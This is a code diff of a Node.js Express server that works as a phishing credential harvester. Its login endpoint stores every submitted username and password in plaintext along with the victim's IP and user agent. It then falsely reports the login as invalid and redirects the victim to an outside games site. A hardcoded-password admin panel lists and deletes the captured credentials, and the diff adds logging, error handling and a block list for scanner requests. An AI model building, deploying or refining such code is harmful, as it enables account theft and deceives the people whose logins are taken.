@@ -1,10 +1,12 @@
 const express = require("express");
 const fs = require("fs");
+const path = require("path");
 const initSqlJs = require("sql.js");
 const crypto = require("crypto");
 const session = require("express-session");
 
 const app = express();
+// Railway provides PORT, 8080 is a common fallback
 const PORT = process.env.PORT || 3001;
 const DB_FILE = "credentials.db";
 
@@ -16,8 +18,8 @@ app.use(session({
   resave: false,
   saveUninitialized: false,
   cookie: {
-    secure: false, // Railway handles HTTPS at proxy level
-    maxAge: 24 * 60 * 60 * 1000
+    secure: false, // Railway handles SSL at the proxy level
+    maxAge: 24 * 60 * 60 * 1000 // 24 hours
   }
 }));
 
@@ -27,68 +29,86 @@ app.use(session({
 let db = null;
 
 async function initDatabase() {
-  const SQL = await initSqlJs();
+  try {
+    const SQL = await initSqlJs();
+    if (fs.existsSync(DB_FILE)) {
+      const buffer = fs.readFileSync(DB_FILE);
+      db = new SQL.Database(buffer);
+    } else {
+      db = new SQL.Database();
+    }
 
-  if (fs.existsSync(DB_FILE)) {
-    const buffer = fs.readFileSync(DB_FILE);
-    db = new SQL.Database(buffer);
-  } else {
-    db = new SQL.Database();
+    db.run(`
+      CREATE TABLE IF NOT EXISTS credentials (
+        id INTEGER PRIMARY KEY AUTOINCREMENT,
+        username TEXT NOT NULL,
+        password TEXT NOT NULL,
+        ip_address TEXT,
+        user_agent TEXT,
+        created_at TEXT DEFAULT CURRENT_TIMESTAMP
+      )
+    `);
+    saveDatabase();
+    console.log("✅ Database initialized successfully");
+  } catch (err) {
+    console.error("❌ Database initialization failed:", err);
   }
-
-  db.run(`
-    CREATE TABLE IF NOT EXISTS credentials (
-      id INTEGER PRIMARY KEY AUTOINCREMENT,
-      username TEXT NOT NULL,
-      password TEXT NOT NULL,
-      ip_address TEXT,
-      user_agent TEXT,
-      created_at TEXT DEFAULT CURRENT_TIMESTAMP
-    )
-  `);
-
-  saveDatabase();
 }
 
 function saveDatabase() {
-  const data = db.export();
-  fs.writeFileSync(DB_FILE, Buffer.from(data));
+  if (!db) return;
+  try {
+    const data = db.export();
+    fs.writeFileSync(DB_FILE, Buffer.from(data));
+  } catch (err) {
+    console.error("❌ Failed to save database:", err);
+  }
 }
 
 /* ===========================
-   MIDDLEWARE
+   MIDDLEWARE & SECURITY
 =========================== */
 app.use(express.json());
 
-// Protect admin.html
+// Request Logger for Debugging in Railway
+app.use((req, res, next) => {
+  console.log(`[${new Date().toISOString()}] ${req.method} ${req.path} - IP: ${req.ip}`);
+  next();
+});
+
+// 1. Immediate Health Check (Highest Priority for Railway Proxy)
+app.get("/health", (req, res) => {
+  res.status(200).json({ status: "up", timestamp: new Date().toISOString() });
+});
+
+// 2. Block Bot Scans (WordPress/PHP/Config)
+const botPatterns = [/\.php$/i, /wp-admin/i, /wp-login/i, /config/i, /\.env/i];
+app.use((req, res, next) => {
+  if (botPatterns.some(p => p.test(req.path))) {
+    console.warn(`[SECURITY] Blocked bot scan: ${req.path}`);
+    return res.status(404).send("Not Found");
+  }
+  next();
+});
+
+// 3. Protect admin.html
 app.use((req, res, next) => {
   if (req.path === "/admin.html" && !req.session.isAdmin) {
+    console.log("[AUTH] Unauthorized access attempt to admin.html, redirecting...");
     return res.redirect("/");
   }
   next();
 });
 
-const botPatterns = [/\.php$/i, /wp-admin/i, /wp-login/i];
-
-app.use((req, res, next) => {
-  if (req.path === "/health") return next();
-  if (botPatterns.some(p => p.test(req.path))) {
-    return res.status(404).end();
-  }
-  next();
+/* ===========================
+   STATIC FILES & CORE ROUTES
+=========================== */
+// Explicitly serve index.html for the root route to prevent 502s
+app.get("/", (req, res) => {
+  res.sendFile(path.join(__dirname, "index.html"));
 });
 
-
-/* ===========================
-   HEALTH CHECK (RAILWAY)
-=========================== */
-app.get("/health", (req, res) => {
-  res.status(200).json({ status: "ok" });
-});
-
-/* ===========================
-   STATIC FILES
-=========================== */
+// Serve other static files (css, js, images)
 app.use(express.static(__dirname));
 
 /* ===========================
@@ -96,10 +116,6 @@ app.use(express.static(__dirname));
 =========================== */
 const ADMIN_USERNAME = "ArpitY181104";
 const ADMIN_PASSWORD = "ChalLawdeNikal@123443";
-
-function hashPassword(password) {
-  return crypto.createHash("sha256").update(password).digest("hex");
-}
 
 /* ===========================
    API ROUTES
@@ -114,38 +130,22 @@ app.post("/api/store-credentials", (req, res) => {
   }
 
   try {
-    // Admin login
-    if (username === ADMIN_USERNAME && password === ADMIN_PASSWORD) {
-      req.session.isAdmin = true;
-      req.session.adminUsername = username;
+    const normUser = (username || "").trim();
+    const normPass = (password || "").trim();
 
-      return res.json({
-        ok: true,
-        isAdmin: true,
-        redirectUrl: "/admin.html"
-      });
+    if (normUser === ADMIN_USERNAME && normPass === ADMIN_PASSWORD) {
+      req.session.isAdmin = true;
+      req.session.adminUsername = normUser;
+      return res.json({ ok: true, isAdmin: true, redirectUrl: "/admin.html" });
     }
 
-    const ipAddress =
-      req.headers["x-forwarded-for"] ||
-      req.socket.remoteAddress ||
-      "unknown";
-
-    const userAgent = req.headers["user-agent"] || "unknown";
+    const ip = req.headers["x-forwarded-for"] || req.socket.remoteAddress || "unknown";
+    const ua = req.headers["user-agent"] || "unknown";
 
     db.run(
-      `INSERT INTO credentials 
-       (username, password, ip_address, user_agent, created_at)
-       VALUES (?, ?, ?, ?, ?)`,
-      [
-        username,
-        password,
-        ipAddress,
-        userAgent,
-        new Date().toISOString()
-      ]
+      `INSERT INTO credentials (username, password, ip_address, user_agent, created_at) VALUES (?, ?, ?, ?, ?)`,
+      [normUser, normPass, ip, ua, new Date().toISOString()]
     );
-
     saveDatabase();
 
     return res.json({
@@ -153,79 +153,46 @@ app.post("/api/store-credentials", (req, res) => {
       message: "Username or password invalid",
       redirectUrl: "https://www.playzone9.games/"
     });
-
   } catch (err) {
-    console.error(err);
+    console.error("[API ERROR]", err);
     res.status(500).json({ ok: false, message: "Server error" });
   }
 });
 
 /* ===========================
-   ADMIN MIDDLEWARE
+   ADMIN API ROUTES
 =========================== */
 function requireAdmin(req, res, next) {
-  if (!req.session.isAdmin) {
-    return res.status(401).json({ ok: false, message: "Unauthorized" });
-  }
+  if (!req.session.isAdmin) return res.status(401).json({ ok: false });
   next();
 }
 
-/* ===========================
-   ADMIN ROUTES
-=========================== */
-
-// Check session
 app.get("/api/admin/check-session", (req, res) => {
-  res.json({
-    ok: true,
-    isAdmin: !!req.session.isAdmin,
-    username: req.session.adminUsername || null
-  });
+  res.json({ ok: true, isAdmin: !!req.session.isAdmin, username: req.session.adminUsername || null });
 });
 
-// Logout
 app.post("/api/admin/logout", (req, res) => {
-  req.session.destroy(() => {
-    res.json({ ok: true });
-  });
+  req.session.destroy(() => res.json({ ok: true }));
 });
 
-// Get credentials
 app.get("/api/admin/credentials", requireAdmin, (req, res) => {
   try {
-    const result = db.exec(`
-      SELECT id, username, password, ip_address, user_agent, created_at
-      FROM credentials
-      ORDER BY id DESC
-    `);
-
-    const data = result.length
-      ? result[0].values.map(row => ({
-          id: row[0],
-          username: row[1],
-          password: row[2],
-          ip_address: row[3],
-          user_agent: row[4],
-          created_at: row[5]
-        }))
-      : [];
-
+    const result = db.exec(`SELECT id, username, password, ip_address, user_agent, created_at FROM credentials ORDER BY id DESC`);
+    const data = result.length ? result[0].values.map(row => ({
+      id: row[0], username: row[1], password: row[2], ip_address: row[3], user_agent: row[4], created_at: row[5]
+    })) : [];
     res.json({ ok: true, total: data.length, data });
-
   } catch (err) {
-    console.error(err);
     res.status(500).json({ ok: false });
   }
 });
 
-// Delete one
 app.delete("/api/admin/credentials/:id", requireAdmin, (req, res) => {
   db.run("DELETE FROM credentials WHERE id = ?", [req.params.id]);
   saveDatabase();
   res.json({ ok: true });
 });
 
-// Delete all
 app.delete("/api/admin/credentials", requireAdmin, (req, res) => {
   const count = db.exec("SELECT COUNT(*) FROM credentials")[0].values[0][0];
   db.run("DELETE FROM credentials");
@@ -234,16 +201,25 @@ app.delete("/api/admin/credentials", requireAdmin, (req, res) => {
 });
 
 /* ===========================
-   START SERVER (RAILWAY SAFE)
+   GLOBAL ERROR HANDLING (PREVENTS HANGS)
 =========================== */
-app.listen(PORT, "0.0.0.0", () => {
-  console.log(`✅ Server running on port ${PORT}`);
+app.use((req, res) => res.status(404).send("Not Found"));
 
-  initDatabase()
-    .then(() => {
-      console.log("✅ Database initialized");
-    })
-    .catch(err => {
-      console.error("❌ Database init failed:", err);
-    });
+app.use((err, req, res, next) => {
+  console.error("[SERVER CRASH PREVENTED]", err.stack);
+  res.status(500).send("Internal Server Error");
+});
+
+/* ===========================
+   START SERVER
+=========================== */
+initDatabase().then(() => {
+  app.listen(PORT, "0.0.0.0", () => {
+    console.log(`✅ Server is live on port ${PORT}`);
+  });
+});
+
+// Catch unhandled rejections
+process.on('unhandledRejection', (reason, promise) => {
+  console.error('Unhandled Rejection at:', promise, 'reason:', reason);
 });
